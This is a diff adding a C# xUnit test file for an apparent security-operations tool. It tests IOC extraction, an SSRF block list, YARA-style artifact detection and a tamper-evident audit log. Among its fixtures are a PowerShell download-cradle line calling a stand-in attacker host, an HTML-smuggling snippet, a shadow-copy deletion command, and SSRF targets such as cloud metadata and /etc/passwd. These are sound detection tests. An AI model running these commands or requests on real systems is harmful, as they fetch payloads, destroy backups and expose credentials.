@@ -1,0 +1,354 @@
+using System.Net;
+using System.Security.Cryptography;
+using System.Text;
+using NineLives.Core.Models;
+using NineLives.Core.Services;
+using Xunit;
+
+namespace NineLives.Tests;
+
+public sealed class CoreAnalysisTests
+{
+    // =========================================================================
+    // IocExtractor Tests
+    // =========================================================================
+
+    [Fact]
+    public void IocExtractor_DefangAndRefang_RoundTripsUrlsEmailsAndDomains()
+    {
+        var extractor = new IocExtractor();
+
+        var defangedUrl = extractor.Defang("https://evil.example.com/login?a=1");
+        Assert.Equal("hxxps://evil[.]example[.]com/login?a=1", defangedUrl);
+        Assert.Equal("https://evil.example.com/login?a=1", extractor.Refang(defangedUrl));
+
+        var defangedHttp = extractor.Defang("http://198.51.100.42/payload.exe");
+        Assert.Equal("hxxp://198[.]51[.]100[.]42/payload[.]exe", defangedHttp);
+        Assert.Equal("http://198.51.100.42/payload.exe", extractor.Refang(defangedHttp));
+
+        var defangedEmail = extractor.Defang("phisher@malicious.org");
+        Assert.Equal("phisher[@]malicious[.]org", defangedEmail);
+        Assert.Equal("phisher@malicious.org", extractor.Refang(defangedEmail));
+
+        // Alternate bracket/paren/brace styles + [:] colon defanging
+        Assert.Equal(
+            "https://c2.attacker.net/stage",
+            extractor.Refang("hxxps[:]//c2(.)attacker{.}net/stage"));
+        Assert.Equal(
+            "ops@threat.io",
+            extractor.Refang("ops(@)threat[.]io"));
+    }
+
+    [Fact]
+    public void IocExtractor_Extract_ParsesAllIndicatorTypesAndDeduplicates()
+    {
+        var extractor = new IocExtractor();
+
+        const string sha256 = "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855";
+        const string sha1 = "da39a3ee5e6b4b0d3255bfef95601890afd80709";
+        const string md5 = "d41d8cd98f00b204e9800998ecf8427e";
+
+        var raw = $"""
+            Alert triggered for cve-2025-12345 and duplicate CVE-2025-12345.
+            Phishing URL: hxxps://login[.]evil-phish[.]com/oauth/token?id=99,
+            Duplicate URL: https://login.evil-phish.com/oauth/token?id=99.
+            Direct IPv4 C2: 198[.]51[.]100[.]77 and repeat 198.51.100.77
+            Direct IPv6 C2: 2606:4700:4700::1111
+            Standalone domain: dropzone[.]attacker[.]xyz
+            Sender: actor[@]spoofed-mail[.]net and ACTOR@SPOOFED-MAIL.NET
+            Hashes:
+              SHA256: {sha256.ToUpperInvariant()} / {sha256}
+              SHA1: {sha1}
+              MD5: {md5}
+            """;
+
+        var iocs = extractor.Extract(raw);
+
+        Assert.Single(iocs, i => i.Type == IocType.Cve && i.Value == "CVE-2025-12345");
+        Assert.Single(iocs, i => i.Type == IocType.Url && i.Value == "https://login.evil-phish.com/oauth/token?id=99");
+        Assert.Single(iocs, i => i.Type == IocType.IpAddress && i.Value == "198.51.100.77");
+        Assert.Single(iocs, i => i.Type == IocType.IpAddress && i.Value == "2606:4700:4700::1111");
+        Assert.Single(iocs, i => i.Type == IocType.Domain && i.Value == "login.evil-phish.com");
+        Assert.Single(iocs, i => i.Type == IocType.Domain && i.Value == "dropzone.attacker.xyz");
+        Assert.Single(iocs, i => i.Type == IocType.Domain && i.Value == "spoofed-mail.net");
+        Assert.Single(iocs, i => i.Type == IocType.Email && i.Value == "actor@spoofed-mail.net");
+        Assert.Single(iocs, i => i.Type == IocType.Sha256 && i.Value == sha256);
+        Assert.Single(iocs, i => i.Type == IocType.Sha1 && i.Value == sha1);
+        Assert.Single(iocs, i => i.Type == IocType.Md5 && i.Value == md5);
+
+        // Defanged values are populated safely
+        var urlIoc = Assert.Single(iocs, i => i.Type == IocType.Url);
+        Assert.StartsWith("hxxps://", urlIoc.DefangedValue);
+        Assert.Contains("[.]", urlIoc.DefangedValue);
+
+        var emailIoc = Assert.Single(iocs, i => i.Type == IocType.Email);
+        Assert.Equal("actor[@]spoofed-mail[.]net", emailIoc.DefangedValue);
+    }
+
+    [Fact]
+    public void IocExtractor_Extract_HandlesNullOrWhitespaceGracefully()
+    {
+        var extractor = new IocExtractor();
+
+        Assert.Empty(extractor.Extract(null));
+        Assert.Empty(extractor.Extract(string.Empty));
+        Assert.Empty(extractor.Extract("   \t\r\n  "));
+    }
+
+    // =========================================================================
+    // SsrfGuard Tests
+    // =========================================================================
+
+    [Theory]
+    [InlineData("127.0.0.1")]
+    [InlineData("10.0.0.1")]
+    [InlineData("172.16.0.1")]
+    [InlineData("192.168.1.1")]
+    [InlineData("169.254.169.254")]
+    [InlineData("100.64.0.1")]
+    [InlineData("::1")]
+    [InlineData("fc00::1")]
+    [InlineData("fe80::1")]
+    [InlineData("::ffff:169.254.169.254")]
+    public void SsrfGuard_IsBlockedIpAddress_BlocksPrivateLoopbackMetadataAndReservedRanges(string ip)
+    {
+        var guard = new SsrfGuard();
+        var parsed = IPAddress.Parse(ip);
+
+        Assert.True(guard.IsBlockedIpAddress(parsed));
+    }
+
+    [Theory]
+    [InlineData("1.1.1.1")]
+    [InlineData("8.8.8.8")]
+    [InlineData("2606:4700:4700::1111")]
+    public void SsrfGuard_IsBlockedIpAddress_AllowsPublicRoutableIps(string ip)
+    {
+        var guard = new SsrfGuard();
+        var parsed = IPAddress.Parse(ip);
+
+        Assert.False(guard.IsBlockedIpAddress(parsed));
+    }
+
+    [Theory]
+    [InlineData("http://127.0.0.1/admin")]
+    [InlineData("http://10.0.0.1/internal")]
+    [InlineData("http://172.16.0.1/panel")]
+    [InlineData("http://192.168.1.1/router")]
+    [InlineData("http://169.254.169.254/latest/meta-data/")]
+    [InlineData("http://100.64.0.1/cgnat")]
+    [InlineData("http://[::1]:8080/")]
+    [InlineData("http://[fc00::1]/")]
+    [InlineData("http://[fe80::1]/")]
+    [InlineData("http://[::ffff:169.254.169.254]/latest/meta-data/")]
+    [InlineData("file:///etc/passwd")]
+    [InlineData("gopher://127.0.0.1:6379/_INFO")]
+    [InlineData("http://localhost/secret")]
+    [InlineData("http://metadata.internal/computeMetadata/v1/")]
+    [InlineData("http://user:pass@1.1.1.1/")]
+    [InlineData("http://docker-proxy:2375/containers/json")]
+    public async Task SsrfGuard_ValidateUrlAsync_BlocksAllSsrfTargets(string url)
+    {
+        var guard = new SsrfGuard();
+
+        var result = await guard.ValidateUrlAsync(url);
+
+        Assert.False(result.IsAllowed);
+        Assert.False(string.IsNullOrWhiteSpace(result.Reason));
+    }
+
+    [Theory]
+    [InlineData("https://1.1.1.1/")]
+    [InlineData("https://8.8.8.8/dns-query")]
+    [InlineData("https://[2606:4700:4700::1111]/")]
+    public async Task SsrfGuard_ValidateUrlAsync_AllowsPublicIpUrls(string url)
+    {
+        var guard = new SsrfGuard();
+
+        var result = await guard.ValidateUrlAsync(url);
+
+        Assert.True(result.IsAllowed, $"Expected '{url}' to be allowed but got: {result.Reason}");
+        Assert.Null(result.Reason);
+        Assert.NotEmpty(result.ResolvedAddresses);
+    }
+
+    // =========================================================================
+    // StaticArtifactAnalyzer Tests
+    // =========================================================================
+
+    [Fact]
+    public void StaticArtifactAnalyzer_DetectsPeMzMagicBytesAndExactDigests()
+    {
+        var analyzer = new StaticArtifactAnalyzer(new IocExtractor());
+
+        // Minimal valid DOS/MZ header pointing e_lfanew (offset 0x3C) to 0x40 with "PE\0\0"
+        var peBytes = new byte[128];
+        peBytes[0] = 0x4D; // 'M'
+        peBytes[1] = 0x5A; // 'Z'
+        BitConverter.GetBytes(0x40).CopyTo(peBytes, 0x3C);
+        peBytes[0x40] = 0x50; // 'P'
+        peBytes[0x41] = 0x45; // 'E'
+        peBytes[0x42] = 0x00;
+        peBytes[0x43] = 0x00;
+        Encoding.ASCII.GetBytes("https://c2.badactor.org/beacon").CopyTo(peBytes, 0x50);
+
+        var result = analyzer.Analyze("dropper.exe", peBytes);
+
+        Assert.Equal("Windows PE Executable (MZ/PE)", result.DetectedFileType);
+        Assert.Equal(peBytes.Length, result.SizeBytes);
+        Assert.Equal(Convert.ToHexStringLower(SHA256.HashData(peBytes)), result.Sha256);
+        Assert.Equal(Convert.ToHexStringLower(SHA1.HashData(peBytes)), result.Sha1);
+        Assert.Equal(Convert.ToHexStringLower(MD5.HashData(peBytes)), result.Md5);
+        Assert.Contains(result.CarvedIocs, i => i.Type == IocType.Url && i.Value == "https://c2.badactor.org/beacon");
+
+        // MZ-only stub without full PE signature
+        var mzOnly = new byte[] { 0x4D, 0x5A, 0x90, 0x00, 0x03, 0x00 };
+        var mzResult = analyzer.Analyze("stub.bin", mzOnly);
+        Assert.Equal("Windows MZ Executable", mzResult.DetectedFileType);
+    }
+
+    [Fact]
+    public void StaticArtifactAnalyzer_DetectsHighEntropyPackedPayload()
+    {
+        var analyzer = new StaticArtifactAnalyzer(new IocExtractor());
+
+        // Uniform distribution across all 256 byte values -> Shannon entropy == 8.0 bits/byte (>= 7.2)
+        var packedPayload = new byte[4096];
+        for (var i = 0; i < packedPayload.Length; i++)
+        {
+            packedPayload[i] = (byte)(i % 256);
+        }
+
+        var result = analyzer.Analyze("packed.bin", packedPayload);
+
+        Assert.True(result.IsHighEntropy);
+        Assert.True(result.ShannonEntropy >= 7.2, $"Expected entropy >= 7.2, got {result.ShannonEntropy}");
+        Assert.Contains(result.Findings, f => f.Contains("High Shannon entropy", StringComparison.OrdinalIgnoreCase));
+    }
+
+    [Fact]
+    public void StaticArtifactAnalyzer_MatchesBuiltInYaraRulesAndCarvesIocs()
+    {
+        var analyzer = new StaticArtifactAnalyzer(new IocExtractor());
+
+        // 1. PowerShell EncodedCommand / DownloadString
+        var psContent = Encoding.UTF8.GetBytes(
+            "powershell.exe -EncodedCommand SQBFAFgA ; (New-Object Net.WebClient).DownloadString('https://stage.evil-ops.net/a.ps1')");
+        var psResult = analyzer.Analyze("loader.ps1", psContent);
+        Assert.Contains(psResult.MatchedRules, r => r.RuleId == "NL-YARA-001");
+        Assert.Contains(psResult.CarvedIocs, i => i.Type == IocType.Url && i.Value == "https://stage.evil-ops.net/a.ps1");
+
+        // 2. HTML smuggling (atob + Blob + createObjectURL)
+        var htmlContent = Encoding.UTF8.GetBytes(
+            "<html><script>const raw = atob('TVqQ'); const b = new Blob([raw]); const u = URL.createObjectURL(b);</script></html>");
+        var htmlResult = analyzer.Analyze("statement.html", htmlContent);
+        Assert.Contains(htmlResult.MatchedRules, r => r.RuleId == "NL-YARA-007");
+        Assert.Equal("HTML / Script Document", htmlResult.DetectedFileType);
+
+        // 3. Ransomware shadow copy deletion
+        var ransomContent = Encoding.UTF8.GetBytes("cmd.exe /c vssadmin delete shadows /all /quiet");
+        var ransomResult = analyzer.Analyze("locker.bat", ransomContent);
+        Assert.Contains(ransomResult.MatchedRules, r => r.RuleId == "NL-YARA-006");
+        Assert.True(ransomResult.RiskScore >= 35);
+
+        // 4. Double-extension lure filename (invoice.pdf.exe)
+        var lurePayload = new byte[64];
+        lurePayload[0] = 0x4D;
+        lurePayload[1] = 0x5A;
+        var lureResult = analyzer.Analyze("invoice.pdf.exe", lurePayload);
+        Assert.Contains(lureResult.MatchedRules, r => r.RuleId == "NL-YARA-010");
+        Assert.True(lureResult.Verdict is ThreatVerdict.Suspicious or ThreatVerdict.Malicious);
+    }
+
+    // =========================================================================
+    // AuditHashChain Tests
+    // =========================================================================
+
+    [Fact]
+    public void AuditHashChain_DeterministicChainingAndTamperDetection()
+    {
+        var chain = new AuditHashChain();
+        Assert.Equal(new string('0', 64), chain.GenesisHash);
+
+        var t0 = new DateTimeOffset(2026, 12, 16, 10, 0, 0, TimeSpan.Zero);
+
+        AuditEntry BuildEntry(long seq, string prevHash, string detailsJson)
+        {
+            var entryId = $"aud_{seq:D4}";
+            var ts = t0.AddSeconds(seq);
+            var hash = chain.ComputeEntryHash(
+                seq, entryId, ts, "analyst@corp.local", NineLivesRoles.SocAnalyst,
+                "SAML2", "10.20.30.40", "case.create", "InvestigationCase", $"CASE-{seq}",
+                "Success", detailsJson, prevHash);
+
+            return new AuditEntry(
+                seq, entryId, ts, "analyst@corp.local", NineLivesRoles.SocAnalyst,
+                "SAML2", "10.20.30.40", "case.create", "InvestigationCase", $"CASE-{seq}",
+                "Success", detailsJson, prevHash, hash);
+        }
+
+        // Deterministic hash verification
+        var e1 = BuildEntry(1, chain.GenesisHash, "{\"step\":1}");
+        var e1Again = BuildEntry(1, chain.GenesisHash, "{\"step\":1}");
+        Assert.Equal(e1.EntryHash, e1Again.EntryHash);
+
+        var e2 = BuildEntry(2, e1.EntryHash, "{\"step\":2}");
+        var e3 = BuildEntry(3, e2.EntryHash, "{\"step\":3}");
+
+        var validResult = chain.VerifyChain([e1, e2, e3]);
+        Assert.True(validResult.IsValid);
+        Assert.Equal(3, validResult.TotalEntries);
+        Assert.Null(validResult.FirstBrokenSequenceId);
+
+        // 1. Tampered DetailsJson detected
+        var tamperedDetails = e2 with { DetailsJson = "{\"step\":999}" };
+        var tamperedResult = chain.VerifyChain([e1, tamperedDetails, e3]);
+        Assert.False(tamperedResult.IsValid);
+        Assert.Equal(2, tamperedResult.FirstBrokenSequenceId);
+
+        // 2. Broken PreviousHash detected
+        var brokenPrev = e2 with { PreviousHash = new string('f', 64) };
+        var brokenPrevResult = chain.VerifyChain([e1, brokenPrev, e3]);
+        Assert.False(brokenPrevResult.IsValid);
+        Assert.Equal(2, brokenPrevResult.FirstBrokenSequenceId);
+
+        // 3. Skipped SequenceId detected (e.g., sequence 1 followed by sequence 3)
+        var skippedResult = chain.VerifyChain([e1, e3]);
+        Assert.False(skippedResult.IsValid);
+        Assert.Equal(3, skippedResult.FirstBrokenSequenceId);
+    }
+
+    [Fact]
+    public void AuditHashChain_FormatAsCef_EscapesHeaderAndExtensionSpecialCharacters()
+    {
+        var chain = new AuditHashChain();
+        var ts = new DateTimeOffset(2026, 12, 16, 10, 5, 0, TimeSpan.Zero);
+
+        var entry = new AuditEntry(
+            SequenceId: 7,
+            EntryId: "aud_0007",
+            TimestampUtc: ts,
+            Actor: @"DOMAIN\analyst=one",
+            ActorRole: NineLivesRoles.DetonationOperator,
+            AuthMethod: "SAML2",
+            SourceIp: "198.51.100.10",
+            Action: @"chamber|burn\force",
+            ResourceType: "DetonationChamber",
+            ResourceId: "chm-1234",
+            Outcome: "Denied",
+            DetailsJson: "{\"note\":\"a=b\\c\nline2\"}",
+            PreviousHash: chain.GenesisHash,
+            EntryHash: new string('a', 64));
+
+        var cef = chain.FormatAsCef(entry);
+
+        Assert.StartsWith("CEF:0|NineLives|CyberSOAR|1.0|", cef);
+        // Header pipes and backslashes are escaped
+        Assert.Contains(@"chamber\|burn\\force|chamber\|burn\\force|8|", cef);
+        // Extension backslashes, equals signs, and newlines are escaped
+        Assert.Contains(@"suser=DOMAIN\\analyst\=one", cef);
+        Assert.Contains(@"msg={""note"":""a\=b\\c\nline2""}", cef);
+        Assert.DoesNotContain("\n", cef);
+        Assert.DoesNotContain("\r", cef);
+    }
+}
